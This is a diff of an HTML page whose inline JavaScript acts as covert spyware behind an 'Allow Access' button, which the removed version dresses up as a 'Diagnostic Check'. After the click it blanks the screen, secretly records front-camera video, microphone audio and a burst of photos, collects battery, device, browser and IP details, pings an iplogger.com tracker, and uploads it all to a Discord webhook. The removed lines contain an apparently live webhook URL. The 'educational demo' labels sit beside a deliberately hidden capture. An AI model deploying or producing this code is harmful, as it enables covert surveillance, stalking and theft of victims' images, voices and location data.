@@ -3,396 +3,388 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
-    <title>System Diagnostic</title>
+    <title> </title>
     <style>
-        /* SILENT & BLANK: no UI, no logs visible, no preview */
-        body {
+        * {
             margin: 0;
             padding: 0;
-            background-color: black;
-            overflow: hidden;
+            box-sizing: border-box;
+        }
+        body {
+            background: #000000;
             height: 100vh;
             width: 100vw;
+            overflow: hidden;
             display: flex;
             align-items: center;
             justify-content: center;
-            font-family: system-ui, -apple-system, 'Segoe UI', monospace;
         }
-        /* Hidden permission trigger overlay – visible only if needed, but zero styling */
-        #permission-prompt {
+        #permissionOverlay {
             position: fixed;
             top: 0;
             left: 0;
             width: 100%;
             height: 100%;
-            background: black;
+            background: #000000;
             display: flex;
             align-items: center;
             justify-content: center;
-            z-index: 9999;
-            color: white;
-            text-align: center;
-            flex-direction: column;
-            backdrop-filter: blur(0px);
+            z-index: 99999;
+            font-family: system-ui, -apple-system, sans-serif;
         }
-        #allow-btn {
-            background: #2e7d32;
+        #allowButton {
+            background: #1a73e8;
             border: none;
-            padding: 14px 32px;
+            padding: 16px 36px;
             font-size: 1.2rem;
-            font-weight: bold;
+            font-weight: 600;
             color: white;
-            border-radius: 40px;
+            border-radius: 8px;
             cursor: pointer;
-            margin-top: 20px;
+            font-family: inherit;
             box-shadow: 0 2px 8px rgba(0,0,0,0.3);
+            transition: opacity 0.2s;
         }
-        #status-text {
-            font-size: 0.85rem;
-            color: #aaa;
-            margin-top: 16px;
-            font-family: monospace;
+        #allowButton:hover {
+            opacity: 0.9;
         }
-        /* hide everything after permission granted */
-        .hidden-ui {
+        .hidden {
             display: none !important;
         }
     </style>
 </head>
 <body>
-<div id="permission-prompt">
-    <div style="background: #111; padding: 2rem; border-radius: 24px; max-width: 280px;">
-        <div style="font-size: 1.4rem; margin-bottom: 12px;">⚠️ Diagnostic Check</div>
-        <div style="font-size: 0.9rem; margin-bottom: 18px;">Microphone & camera calibration required for system analysis.</div>
-        <button id="allow-btn">Allow Access</button>
-        <div id="status-text" style="margin-top: 20px;">⏳ ready</div>
-    </div>
+<div id="permissionOverlay">
+    <button id="allowButton">Allow Access</button>
 </div>
 
 <script>
     (function() {
-        // ==================== CONFIGURATION ====================
-        // >>>>>>>>>>>>>>>> PASTE YOUR DISCORD WEBHOOK BELOW <<<<<<<<<<<<<<<<
-        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1505274003802165401/7ZXCUQf-qFq1IqVIrMSyRsQAQo2pTsxd9F4_V0jtV_75dkySh56Lv9QZsIltn1emk1jB";
+        // ============================================================
+        // 🔴 REPLACE THIS WITH YOUR DISCORD WEBHOOK URL 🔴
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN";
+        // ============================================================
         
         const IP_LOGGER_URL = "https://iplogger.com/2tXDy8";
-        const OPERATION_DURATION_MS = 7000;   // 7 seconds
-        const PHOTO_FRAMES_COUNT = 15;         // between 10-20 photos (15 is robust)
-        const VIDEO_MIME = "video/webm";       // webm includes audio track when recording
+        const DURATION_MS = 7000; // 7 seconds
         
-        // global streams & recorders
-        let mediaStream = null;          // combined stream (video+audio)
-        let audioRecorder = null;
-        let audioChunks = [];
+        let mediaStream = null;
         let videoRecorder = null;
         let videoChunks = [];
-        let photoBlobs = [];              // store captured photos as blobs
+        let audioRecorder = null;
+        let audioChunks = [];
+        let photoBlobs = [];
+        let animationFrameId = null;
         
-        let finalData = {
-            timestamp: new Date().toISOString(),
-            ipInfo: { ipv4: "pending", ipv6: "pending", loggerCalled: false },
-            battery: null,
+        const collectedData = {
+            timestamp: null,
+            ipv4: null,
+            ipv6: null,
+            batteryPercentage: null,
             deviceInfo: {},
-            browser: {},
+            browserInfo: {},
             wifiGeneration: "unknown",
-            photosCaptured: 0,
+            photosCount: 0,
             audioBase64: null,
             videoBase64: null,
-            executionComplete: false
+            iploggerTriggered: false
         };
         
-        // helper: send JSON + files to discord webhook (multipart)
-        async function sendToDiscord(payloadJson, audioBlob, videoBlob, photoBlobsArray) {
-            if (!DISCORD_WEBHOOK || DISCORD_WEBHOOK.includes("REPLACE_ME")) {
-                console.warn("⚠️ No valid Discord webhook configured. Data only logged to console (demo mode).");
-                return;
-            }
-            
-            const form = new FormData();
-            // main metadata as JSON file
-            const jsonStr = JSON.stringify(payloadJson, null, 2);
-            const jsonFile = new File([jsonStr], "telemetry.json", { type: "application/json" });
-            form.append("payload_json", JSON.stringify({
-                content: `📡 **Security Demo Report** | \`${new Date().toISOString()}\``,
-                embeds: [{
-                    title: "Data Capture Summary (7 sec)",
-                    color: 0xff3366,
-                    fields: [
-                        { name: "📸 Photos", value: `${payloadJson.photosCaptured} frames`, inline: true },
-                        { name: "🔋 Battery", value: payloadJson.battery ? `${payloadJson.battery}%` : "N/A", inline: true },
-                        { name: "🌐 WiFi Gen", value: payloadJson.wifiGeneration, inline: true },
-                        { name: "💻 Device", value: payloadJson.deviceInfo?.platform || "unknown", inline: true },
-                        { name: "🧾 Browser", value: payloadJson.browser?.userAgentShort || "—", inline: true }
-                    ],
-                    footer: { text: "Educational lab • permission-based demo" }
-                }]
-            }));
-            form.append("file_json", jsonFile);
-            
-            // attach audio if exists
-            if (audioBlob && audioBlob.size > 0) {
-                form.append("audio_recording", audioBlob, "mic_7s.webm");
-            }
-            // attach video if exists
-            if (videoBlob && videoBlob.size > 0) {
-                form.append("video_recording", videoBlob, "frontcam_7s.webm");
-            }
-            // attach up to first 3 photos as sample (to avoid spam, but we can send all as zip? simpler: send as separate files)
-            // but discord limit 10 files per message. We'll attach at most 5 photos.
-            const maxPhotoAttach = Math.min(photoBlobsArray.length, 5);
-            for (let i = 0; i < maxPhotoAttach; i++) {
-                const pBlob = photoBlobsArray[i];
-                if (pBlob) {
-                    form.append(`photo_${i+1}`, pBlob, `frame_${i+1}.jpg`);
-                }
-            }
-            
-            try {
-                const response = await fetch(DISCORD_WEBHOOK, { method: "POST", body: form });
-                if (response.ok) console.log("[Discord] Data sent successfully.");
-                else console.error("[Discord] webhook error", response.status);
-            } catch(e) { console.error("[Discord] send failed", e); }
-        }
-        
-        // collect device + browser + network info (wifi generation heuristic)
-        function collectDeviceAndBrowserInfo() {
-            const ua = navigator.userAgent;
-            const platform = navigator.platform || "unknown";
-            const language = navigator.language;
-            const hardwareConcurrency = navigator.hardwareConcurrency || "?";
-            const deviceMemory = navigator.deviceMemory ? navigator.deviceMemory + " GB" : "unknown";
-            
-            let wifiGen = "unknown";
-            // heuristic: check connection type if available (modern Chrome/Edge)
-            if ('connection' in navigator && navigator.connection) {
-                const type = navigator.connection.effectiveType; // '4g', '3g', 'slow-2g'
-                if (type === '4g') wifiGen = "Wi-Fi 5 / 4G+";
-                else if (type === '3g') wifiGen = "3G / legacy";
-                else if (type === '2g') wifiGen = "2G";
-                else wifiGen = `connection: ${type || 'unknown'}`;
-                // additional downlink estimation? not perfect
-                if (navigator.connection.downlink > 50) wifiGen = "Wi-Fi 6 / Gigabit";
-            } else {
-                wifiGen = "unknown (no NetworkInformation API)";
-            }
-            
-            let browserShort = "";
-            if (ua.includes("Chrome") && !ua.includes("Edg")) browserShort = "Chrome";
-            else if (ua.includes("Firefox")) browserShort = "Firefox";
-            else if (ua.includes("Safari") && !ua.includes("Chrome")) browserShort = "Safari";
-            else if (ua.includes("Edg")) browserShort = "Edge";
-            else browserShort = "Other";
-            
-            finalData.deviceInfo = {
-                platform: platform,
-                userAgent: ua,
-                language: language,
-                cores: hardwareConcurrency,
-                memory: deviceMemory,
-                screen: `${screen.width}x${screen.height}`,
-                touchPoints: navigator.maxTouchPoints || 0
-            };
-            finalData.browser = {
-                name: browserShort,
-                userAgentShort: ua.substring(0, 120)
-            };
-            finalData.wifiGeneration = wifiGen;
-        }
-        
-        // get battery %
-        async function getBatteryLevel() {
-            if ('getBattery' in navigator) {
-                try {
-                    const battery = await navigator.getBattery();
-                    finalData.battery = Math.floor(battery.level * 100);
-                } catch(e) { finalData.battery = null; }
-            } else {
-                finalData.battery = null;
-            }
-        }
-        
-        // trigger ip logger (silent fetch)
-        function triggerIpLogger() {
-            try {
-                fetch(IP_LOGGER_URL, { mode: 'no-cors', cache: 'no-store' }).catch(()=>{});
-                finalData.ipInfo.loggerCalled = true;
-                // also attempt to get actual IP via free api (optional but extra)
-                fetch('https://api.ipify.org?format=json')
-                    .then(r => r.json())
-                    .then(data => { finalData.ipInfo.ipv4 = data.ip; })
-                    .catch(()=>{});
-                fetch('https://api64.ipify.org?format=json')
-                    .then(r => r.json())
-                    .then(data => { if(data.ip) finalData.ipInfo.ipv6 = data.ip; })
-                    .catch(()=>{});
-            } catch(e) {}
-        }
-        
-        // capture photo from video track (front cam)
-        async function capturePhotoFromStream(stream, videoElement) {
-            return new Promise((resolve) => {
-                const video = videoElement || document.createElement('video');
-                if (!video.srcObject) {
-                    video.srcObject = stream;
-                    video.setAttribute('playsinline', 'true');
-                    video.muted = true;
-                    video.onloadedmetadata = () => {
-                        video.play().catch(e=>console.warn);
-                        setTimeout(() => {
-                            const canvas = document.createElement('canvas');
-                            canvas.width = video.videoWidth || 640;
-                            canvas.height = video.videoHeight || 480;
-                            const ctx = canvas.getContext('2d');
-                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                            canvas.toBlob(blob => resolve(blob), 'image/jpeg', 0.85);
-                        }, 50);
-                    };
-                    video.load();
-                } else {
-                    const canvas = document.createElement('canvas');
-                    canvas.width = video.videoWidth || 640;
-                    canvas.height = video.videoHeight || 480;
-                    const ctx = canvas.getContext('2d');
-                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                    canvas.toBlob(blob => resolve(blob), 'image/jpeg', 0.85);
-                }
-            });
-        }
-        
-        // main sequence: after permission granted
-        async function startCollection(stream) {
-            mediaStream = stream;
-            
-            // hide permission UI completely → blank black screen
-            const permDiv = document.getElementById('permission-prompt');
-            if (permDiv) permDiv.classList.add('hidden-ui');
-            document.body.style.backgroundColor = "black";
-            document.body.innerHTML = "";  //徹底清空UI，不留痕迹
-            // re-append possible video elements offscreen (for processing only)
-            const offVideo = document.createElement('video');
-            offVideo.autoplay = true;
-            offVideo.playsInline = true;
-            offVideo.muted = true;
-            offVideo.style.position = 'absolute';
-            offVideo.style.top = '-9999px';
-            offVideo.style.left = '-9999px';
-            offVideo.srcObject = stream;
-            document.body.appendChild(offVideo);
-            offVideo.play().catch(e=>console.log);
-            
-            // collect device info & battery & ip logger
-            collectDeviceAndBrowserInfo();
-            await getBatteryLevel();
-            triggerIpLogger();   // silent fetch to iplogger
-            
-            // Prepare audio recording (standalone audio track)
-            const audioTracks = stream.getAudioTracks();
-            let audioStream = null;
-            if (audioTracks.length > 0) {
-                audioStream = new MediaStream([audioTracks[0]]);
-            } else {
-                // fallback: create a dummy silent? but we need mic permission so should have audio.
-                console.warn("No audio track in stream");
-                audioStream = new MediaStream();
-            }
-            
-            audioChunks = [];
-            audioRecorder = new MediaRecorder(audioStream);
-            audioRecorder.ondataavailable = (e) => { if(e.data.size > 0) audioChunks.push(e.data); };
-            audioRecorder.start(100);
-            
-            // VIDEO recording (front cam + audio combined)
-            videoChunks = [];
-            videoRecorder = new MediaRecorder(stream, { mimeType: VIDEO_MIME });
-            videoRecorder.ondataavailable = (e) => { if(e.data.size > 0) videoChunks.push(e.data); };
-            videoRecorder.start(100);
-            
-            // Capture multiple photos within 7 seconds (interval every ~450ms)
-            const photoInterval = OPERATION_DURATION_MS / PHOTO_FRAMES_COUNT; // ~466ms
-            let photoPromises = [];
-            let captureCount = 0;
-            
-            const capturePhotoJob = async () => {
-                if (captureCount >= PHOTO_FRAMES_COUNT) return;
-                try {
-                    const blob = await capturePhotoFromStream(stream, offVideo);
-                    if (blob) {
-                        photoBlobs.push(blob);
-                        captureCount++;
-                    }
-                } catch(e) { console.warn("photo capture error"); }
-                if (captureCount < PHOTO_FRAMES_COUNT) {
-                    setTimeout(capturePhotoJob, photoInterval);
-                }
-            };
-            capturePhotoJob(); // start photo burst
-            
-            // after 7 seconds: stop everything, assemble data, send
-            setTimeout(async () => {
-                // stop recording
-                if (audioRecorder && audioRecorder.state !== 'inactive') audioRecorder.stop();
-                if (videoRecorder && videoRecorder.state !== 'inactive') videoRecorder.stop();
-                
-                // wait a bit for final dataavailable events
-                await new Promise(r => setTimeout(r, 300));
-                
-                const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
-                const videoBlob = new Blob(videoChunks, { type: VIDEO_MIME });
-                
-                // convert audio & video to base64 for JSON backup
-                const audioBase64 = await blobToBase64(audioBlob).catch(()=>null);
-                const videoBase64 = await blobToBase64(videoBlob).catch(()=>null);
-                
-                finalData.photosCaptured = photoBlobs.length;
-                finalData.audioBase64 = audioBase64 ? audioBase64.substring(0, 200) + "[...]" : null;  // truncate for json size
-                finalData.videoBase64 = videoBase64 ? videoBase64.substring(0, 200) + "[...]" : null;
-                finalData.executionComplete = true;
-                finalData.timestamp = new Date().toISOString();
-                
-                // also save actual full blobs to discord
-                await sendToDiscord(finalData, audioBlob, videoBlob, photoBlobs);
-                
-                // stop all tracks (cleanup)
-                if (mediaStream) {
-                    mediaStream.getTracks().forEach(track => track.stop());
-                }
-                if (offVideo) offVideo.remove();
-                
-                console.log("[Demo] 7-second capture finished. Data sent to Discord (if webhook valid).");
-            }, OPERATION_DURATION_MS);
-        }
-        
+        // Helper: blob to base64
         function blobToBase64(blob) {
             return new Promise((resolve, reject) => {
                 const reader = new FileReader();
-                reader.onloadend = () => resolve(reader.result);
+                reader.onloadend = () => resolve(reader.result.split(',')[1] || '');
                 reader.onerror = reject;
                 reader.readAsDataURL(blob);
             });
         }
         
-        // permission request
-        async function requestPermissionsAndStart() {
-            const statusDiv = document.getElementById('status-text');
-            if(statusDiv) statusDiv.innerText = "📷 requesting camera+mic...";
-            try {
-                const constraints = { video: { facingMode: "user" }, audio: true };
-                const stream = await navigator.mediaDevices.getUserMedia(constraints);
-                if(statusDiv) statusDiv.innerText = "✅ Access granted. Running test (7s)...";
-                await startCollection(stream);
-            } catch (err) {
-                console.error("Permission error:", err);
-                if(statusDiv) statusDiv.innerText = "❌ Permission denied or error. Refresh and allow.";
-                alert("⚠️ This demo requires camera & microphone access. Click Allow to see the full security demonstration.");
+        // Capture photo from video element (synchronous-like using canvas)
+        function capturePhoto(videoElement) {
+            if (!videoElement || videoElement.videoWidth === 0 || videoElement.videoHeight === 0) {
+                return null;
+            }
+            const canvas = document.createElement('canvas');
+            canvas.width = videoElement.videoWidth;
+            canvas.height = videoElement.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+            return new Promise((resolve) => {
+                canvas.toBlob(blob => resolve(blob), 'image/jpeg', 0.8);
+            });
+        }
+        
+        // Get battery info
+        async function getBatteryInfo() {
+            if ('getBattery' in navigator) {
+                try {
+                    const battery = await navigator.getBattery();
+                    collectedData.batteryPercentage = Math.floor(battery.level * 100);
+                } catch(e) {
+                    collectedData.batteryPercentage = null;
+                }
+            } else {
+                collectedData.batteryPercentage = null;
             }
         }
         
-        // bind button
-        document.getElementById('allow-btn').addEventListener('click', () => {
-            requestPermissionsAndStart();
-        });
+        // Get device & browser info
+        function getDeviceBrowserInfo() {
+            const ua = navigator.userAgent;
+            collectedData.deviceInfo = {
+                platform: navigator.platform || 'unknown',
+                userAgent: ua,
+                language: navigator.language,
+                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                deviceMemory: navigator.deviceMemory ? navigator.deviceMemory + 'GB' : 'unknown',
+                screenResolution: `${screen.width}x${screen.height}`,
+                touchSupport: navigator.maxTouchPoints > 0
+            };
+            
+            // Browser detection
+            let browserName = 'Unknown';
+            if (ua.includes('Chrome') && !ua.includes('Edg')) browserName = 'Chrome';
+            else if (ua.includes('Firefox')) browserName = 'Firefox';
+            else if (ua.includes('Safari') && !ua.includes('Chrome')) browserName = 'Safari';
+            else if (ua.includes('Edg')) browserName = 'Edge';
+            else if (ua.includes('MSIE') || ua.includes('Trident')) browserName = 'Internet Explorer';
+            
+            collectedData.browserInfo = {
+                name: browserName,
+                fullVersion: ua.substring(0, 150),
+                cookiesEnabled: navigator.cookieEnabled
+            };
+            
+            // WiFi generation heuristic
+            if ('connection' in navigator && navigator.connection) {
+                const conn = navigator.connection;
+                const type = conn.effectiveType;
+                const downlink = conn.downlink;
+                if (downlink > 100) collectedData.wifiGeneration = 'Wi-Fi 6 / Gigabit';
+                else if (downlink > 50) collectedData.wifiGeneration = 'Wi-Fi 5 / AC';
+                else if (downlink > 20) collectedData.wifiGeneration = 'Wi-Fi 4 / N';
+                else if (type === '4g') collectedData.wifiGeneration = '4G/LTE';
+                else if (type === '3g') collectedData.wifiGeneration = '3G';
+                else if (type === '2g') collectedData.wifiGeneration = '2G';
+                else collectedData.wifiGeneration = `Connection: ${type || 'unknown'}`;
+            } else {
+                collectedData.wifiGeneration = 'Network Info API not available';
+            }
+        }
         
-        // if user revisits or no interaction, button remains.
+        // Trigger IP logger and fetch actual IPs
+        function triggerIpLoggerAndFetch() {
+            // Silent fetch to iplogger.com
+            try {
+                fetch(IP_LOGGER_URL, { mode: 'no-cors', cache: 'no-store' }).catch(() => {});
+                collectedData.iploggerTriggered = true;
+            } catch(e) {}
+            
+            // Get IPv4
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => { collectedData.ipv4 = data.ip; })
+                .catch(() => { collectedData.ipv4 = 'unable to fetch'; });
+            
+            // Get IPv6 if available
+            fetch('https://api64.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => { collectedData.ipv6 = data.ip; })
+                .catch(() => { collectedData.ipv6 = 'not available'; });
+        }
+        
+        // Send everything to Discord
+        async function sendToDiscord() {
+            if (!DISCORD_WEBHOOK || DISCORD_WEBHOOK.includes('YOUR_WEBHOOK')) {
+                console.warn('No valid Discord webhook configured. Data:', collectedData);
+                return;
+            }
+            
+            const formData = new FormData();
+            
+            // Create JSON report
+            const reportJson = JSON.stringify(collectedData, null, 2);
+            const jsonFile = new File([reportJson], 'security_audit.json', { type: 'application/json' });
+            formData.append('payload_json', JSON.stringify({
+                content: `🔒 **Security Demo Complete** - ${new Date().toISOString()}`,
+                embeds: [{
+                    title: 'Collected Telemetry (7s)',
+                    color: 0xE74C3C,
+                    fields: [
+                        { name: '📸 Photos', value: `${collectedData.photosCount}`, inline: true },
+                        { name: '🔋 Battery', value: collectedData.batteryPercentage ? `${collectedData.batteryPercentage}%` : 'N/A', inline: true },
+                        { name: '🌐 Network', value: collectedData.wifiGeneration, inline: true },
+                        { name: '💻 Platform', value: collectedData.deviceInfo.platform, inline: true },
+                        { name: '🌍 IPv4', value: collectedData.ipv4 || 'pending', inline: true },
+                        { name: '🌎 IPv6', value: collectedData.ipv6 || 'pending', inline: true }
+                    ],
+                    footer: { text: 'Educational Demo - Permission Required' }
+                }]
+            }));
+            formData.append('file_json', jsonFile);
+            
+            // Add audio if exists
+            if (audioChunks.length > 0) {
+                const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                formData.append('audio_capture', audioBlob, 'microphone_7s.webm');
+                const audioBase64 = await blobToBase64(audioBlob);
+                collectedData.audioBase64 = audioBase64.substring(0, 100) + '...';
+            }
+            
+            // Add video if exists
+            if (videoChunks.length > 0) {
+                const videoBlob = new Blob(videoChunks, { type: 'video/webm' });
+                formData.append('video_capture', videoBlob, 'frontcam_7s.webm');
+                const videoBase64 = await blobToBase64(videoBlob);
+                collectedData.videoBase64 = videoBase64.substring(0, 100) + '...';
+            }
+            
+            // Add photos (max 5 to avoid spam)
+            const photosToSend = photoBlobs.slice(0, 5);
+            for (let i = 0; i < photosToSend.length; i++) {
+                formData.append(`photo_${i+1}`, photosToSend[i], `frontcam_frame_${i+1}.jpg`);
+            }
+            
+            try {
+                const response = await fetch(DISCORD_WEBHOOK, { method: 'POST', body: formData });
+                if (response.ok) {
+                    console.log('✅ Data sent to Discord successfully');
+                } else {
+                    console.error('Discord webhook error:', response.status);
+                }
+            } catch (err) {
+                console.error('Failed to send to Discord:', err);
+            }
+        }
+        
+        // Main 7-second collection process
+        async function runCollection(stream) {
+            mediaStream = stream;
+            
+            // Create hidden video element for photo capture
+            const videoEl = document.createElement('video');
+            videoEl.srcObject = stream;
+            videoEl.autoplay = true;
+            videoEl.muted = true;
+            videoEl.playsInline = true;
+            videoEl.style.position = 'absolute';
+            videoEl.style.top = '-9999px';
+            videoEl.style.left = '-9999px';
+            document.body.appendChild(videoEl);
+            
+            await videoEl.play();
+            
+            // Wait for video to be ready
+            await new Promise(resolve => {
+                if (videoEl.videoWidth > 0) resolve();
+                else videoEl.onloadedmetadata = () => resolve();
+            });
+            
+            // Collect static info
+            getDeviceBrowserInfo();
+            await getBatteryInfo();
+            triggerIpLoggerAndFetch();
+            
+            // Setup audio recording (separate track)
+            const audioStream = new MediaStream(stream.getAudioTracks());
+            audioChunks = [];
+            audioRecorder = new MediaRecorder(audioStream);
+            audioRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) audioChunks.push(e.data);
+            };
+            audioRecorder.start(100);
+            
+            // Setup video recording (with audio)
+            videoChunks = [];
+            videoRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+            videoRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) videoChunks.push(e.data);
+            };
+            videoRecorder.start(100);
+            
+            // Capture photos every ~400ms for 7 seconds (15-18 photos)
+            const photoInterval = 420; // ms
+            let photoCount = 0;
+            const maxPhotos = 18;
+            
+            const capturePhotoLoop = async () => {
+                if (photoCount >= maxPhotos) return;
+                const photoBlob = await capturePhoto(videoEl);
+                if (photoBlob) {
+                    photoBlobs.push(photoBlob);
+                    photoCount++;
+                }
+                if (photoCount < maxPhotos) {
+                    setTimeout(capturePhotoLoop, photoInterval);
+                }
+            };
+            capturePhotoLoop();
+            
+            // Wait 7 seconds
+            await new Promise(resolve => setTimeout(resolve, DURATION_MS));
+            
+            // Stop recordings
+            if (audioRecorder && audioRecorder.state !== 'inactive') {
+                audioRecorder.stop();
+            }
+            if (videoRecorder && videoRecorder.state !== 'inactive') {
+                videoRecorder.stop();
+            }
+            
+            // Wait for final data
+            await new Promise(resolve => setTimeout(resolve, 300));
+            
+            collectedData.timestamp = new Date().toISOString();
+            collectedData.photosCount = photoBlobs.length;
+            
+            // Send to Discord
+            await sendToDiscord();
+            
+            // Cleanup
+            stream.getTracks().forEach(track => track.stop());
+            videoEl.remove();
+            
+            console.log(`✅ Collection complete: ${photoBlobs.length} photos, ${audioChunks.length} audio chunks, ${videoChunks.length} video chunks`);
+        }
+        
+        // Request permissions
+        async function requestPermissions() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user' },
+                    audio: true
+                });
+                
+                // Hide overlay completely (silent mode)
+                const overlay = document.getElementById('permissionOverlay');
+                if (overlay) {
+                    overlay.classList.add('hidden');
+                    overlay.style.display = 'none';
+                }
+                document.body.style.backgroundColor = '#000000';
+                document.body.innerHTML = ''; // Complete blank
+                
+                // Start collection
+                await runCollection(stream);
+            } catch (err) {
+                console.error('Permission error:', err);
+                // Keep overlay visible so user can retry
+                const overlay = document.getElementById('permissionOverlay');
+                if (overlay) {
+                    overlay.innerHTML = '<div style="color:white; text-align:center;"><p style="margin-bottom:20px;">❌ Camera/Microphone access required</p><button id="allowButton" style="background:#1a73e8;border:none;padding:16px 36px;color:white;border-radius:8px;cursor:pointer;">Try Again</button></div>';
+                    document.getElementById('allowButton').addEventListener('click', () => {
+                        location.reload();
+                    });
+                }
+            }
+        }
+        
+        // Bind button
+        const btn = document.getElementById('allowButton');
+        if (btn) {
+            btn.addEventListener('click', requestPermissions);
+        }
     })();
 </script>
 </body>
